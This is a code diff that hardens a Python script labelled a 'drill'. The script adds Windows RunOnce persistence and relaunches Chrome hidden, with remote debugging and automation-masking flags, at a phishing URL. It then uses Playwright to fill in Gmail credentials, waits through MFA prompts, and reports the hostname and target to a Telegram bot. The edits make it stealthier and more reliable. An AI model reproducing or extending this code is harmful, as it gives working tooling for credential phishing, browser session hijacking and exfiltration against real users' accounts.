@@ -11,11 +11,7 @@ PHISH_URL = f"{PROXY_URL}/phish/gmail?campaign=module9"
 DEBUG_LOG = "conductor_debug.log"
 CHROME_PATH = r"C:\Program Files (x86)\Google\Chrome\Application\chrome.exe"
 
-logging.basicConfig(
-    level=logging.INFO,
-    format='%(asctime)s [CONDUCTION] %(message)s',
-    handlers=[logging.FileHandler(DEBUG_LOG), logging.StreamHandler(sys.stdout)]
-)
+logging.basicConfig(level=logging.INFO, format='%(asctime)s [CONDUCTION] %(message)s', handlers=[logging.FileHandler(DEBUG_LOG), logging.StreamHandler(sys.stdout)])
 
 class ConductionEngine:
     def __init__(self):
@@ -30,10 +26,7 @@ class ConductionEngine:
             return True
         except:
             try:
-                subprocess.Popen([sys.executable, "tunnel.py"], 
-                                 stdout=subprocess.DEVNULL, 
-                                 stderr=subprocess.DEVNULL,
-                                 creationflags=subprocess.CREATE_NO_WINDOW if os.name == 'nt' else 0)
+                subprocess.Popen([sys.executable, "tunnel.py"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, creationflags=subprocess.CREATE_NO_WINDOW if os.name == 'nt' else 0)
                 time.sleep(5)
                 return True
             except:
@@ -44,35 +37,31 @@ class ConductionEngine:
         try:
             with winreg.CreateKey(winreg.HKEY_LOCAL_MACHINE, key_path) as key:
                 winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "INITIATED")
+                winreg.FlushKey(key)
         except:
             try:
                 with winreg.CreateKey(winreg.HKEY_CURRENT_USER, key_path) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "FALLBACK")
+                    winreg.FlushKey(key)
             except: pass
 
         try:
             with winreg.CreateKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\RunOnce") as key:
-                winreg.SetValueEx(key, "DrillConductor", 0, winreg.REG_SZ, f"python {os.path.abspath(__file__)}")
+                winreg.SetValueEx(key, "DrillConductor", 0, winreg.REG_SZ, f'python "{os.path.abspath(__file__)}"')
+                winreg.FlushKey(key)
         except: pass
 
     async def execute_hijack(self):
         try:
-            subprocess.run(["taskkill", "/F", "/IM", "chrome.exe", "/T"], capture_output=True)
+            subprocess.run(["taskkill", "/F", "/IM", "chrome.exe", "/T"], capture_output=True, creationflags=subprocess.CREATE_NO_WINDOW)
         except: pass
 
         user_data = os.path.join(os.environ.get("TEMP", ""), "drill_prof")
         if not os.path.exists(user_data): os.makedirs(user_data)
         
-        chrome_cmd = [
-            CHROME_PATH,
-            "--remote-debugging-port=9222",
-            f"--user-data-dir={user_data}",
-            "--no-first-run",
-            "--no-default-browser-check",
-            PHISH_URL
-        ]
+        chrome_cmd = [CHROME_PATH, "--remote-debugging-port=9222", f"--user-data-dir={user_data}", "--no-first-run", "--no-default-browser-check", "--disable-blink-features=AutomationControlled", PHISH_URL]
         
-        proc = subprocess.Popen(chrome_cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        proc = subprocess.Popen(chrome_cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, creationflags=subprocess.CREATE_NO_WINDOW)
         await asyncio.sleep(5)
 
         async with async_playwright() as p:
@@ -81,11 +70,11 @@ class ConductionEngine:
                 context = browser.contexts[0]
                 page = context.pages[0] if context.pages else await context.new_page()
                 
-                email_selectors = ["input[type='email']", "input[name='identifier']"]
+                email_selectors = ["input[type='email']", "input[name='identifier']", "#identifierId"]
                 email_field = None
                 for selector in email_selectors:
                     try:
-                        email_field = await page.wait_for_selector(selector, timeout=20000)
+                        email_field = await page.wait_for_selector(selector, timeout=15000)
                         if email_field: break
                     except: continue
                 
@@ -95,18 +84,20 @@ class ConductionEngine:
                 await page.keyboard.press("Enter")
                 await asyncio.sleep(5)
 
-                if "Verify it's you" in await page.content() or "Check your phone" in await page.content():
-                    self.log("[ALERT] CHALLENGE DETECTED. 60S INTERACTIVITY WINDOW OPEN.")
-                    start_time = time.time()
-                    while time.time() - start_time < 60:
-                        if "password" in (await page.content()).lower(): break
-                        await asyncio.sleep(2)
+                for _ in range(30):
+                    content = (await page.content()).lower()
+                    if "verify it's you" in content or "check your phone" in content or "confirm your screen lock" in content:
+                        self.log("[ALERT] MFA CHALLENGE DETECTED. INTERACTIVE WINDOW OPEN.")
+                        await asyncio.sleep(5)
+                    elif "password" in content:
+                        break
+                    await asyncio.sleep(2)
 
-                pass_selectors = ["input[type='password']", "input[name='password']"]
+                pass_selectors = ["input[type='password']", "input[name='password']", "#password input"]
                 pass_field = None
                 for selector in pass_selectors:
                     try:
-                        pass_field = await page.wait_for_selector(selector, timeout=15000)
+                        pass_field = await page.wait_for_selector(selector, timeout=10000)
                         if pass_field: break
                     except: continue
 
@@ -115,32 +106,32 @@ class ConductionEngine:
                 await pass_field.fill(GMAIL_PASS)
                 await page.keyboard.press("Enter")
                 
-                await page.wait_for_load_state("networkidle", timeout=30000)
-                await asyncio.sleep(15)
+                try:
+                    await page.wait_for_load_state("networkidle", timeout=20000)
+                except: pass
+                await asyncio.sleep(10)
                 
                 self.success = True
             except Exception as e:
                 self.log(f"HIJACK_FAIL: {str(e)}")
             finally:
-                await asyncio.sleep(5)
                 try: proc.terminate()
                 except: pass
 
     def send_victory_beacon(self):
         try:
-            with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Drill\Phase9", 0, winreg.KEY_WRITE) as key:
-                winreg.SetValueEx(key, "WeaponStatus", 0, winreg.REG_SZ, "HARVEST_EXFILTRATED")
-        except:
+            path = r"SOFTWARE\Drill\Phase9"
             try:
-                with winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"SOFTWARE\Drill\Phase9", 0, winreg.KEY_WRITE) as key:
+                with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_WRITE) as key:
                     winreg.SetValueEx(key, "WeaponStatus", 0, winreg.REG_SZ, "HARVEST_EXFILTRATED")
-            except: pass
+                    winreg.FlushKey(key)
+            except:
+                with winreg.OpenKey(winreg.HKEY_CURRENT_USER, path, 0, winreg.KEY_WRITE) as key:
+                    winreg.SetValueEx(key, "WeaponStatus", 0, winreg.REG_SZ, "HARVEST_EXFILTRATED")
+                    winreg.FlushKey(key)
+        except: pass
 
-        payload = {
-            "chat_id": CHAT_ID,
-            "text": f"🛑 <b>CONDUCTION SUCCESSFUL</b>\n\n<b>Host:</b> {socket.gethostname()}\n<b>Technique:</b> Origin Hijack\n<b>Target:</b> {GMAIL_USER}\n\n<b>Status:</b> HARVEST_EXFILTRATED",
-            "parse_mode": "HTML"
-        }
+        payload = {"chat_id": CHAT_ID, "text": f"🛑 <b>CONDUCTION SUCCESSFUL</b>\n\n<b>Host:</b> {socket.gethostname()}\n<b>Technique:</b> Origin Hijack\n<b>Target:</b> {GMAIL_USER}\n\n<b>Status:</b> HARVEST_EXFILTRATED", "parse_mode": "HTML"}
         try: requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", json=payload, timeout=10)
         except: pass
 
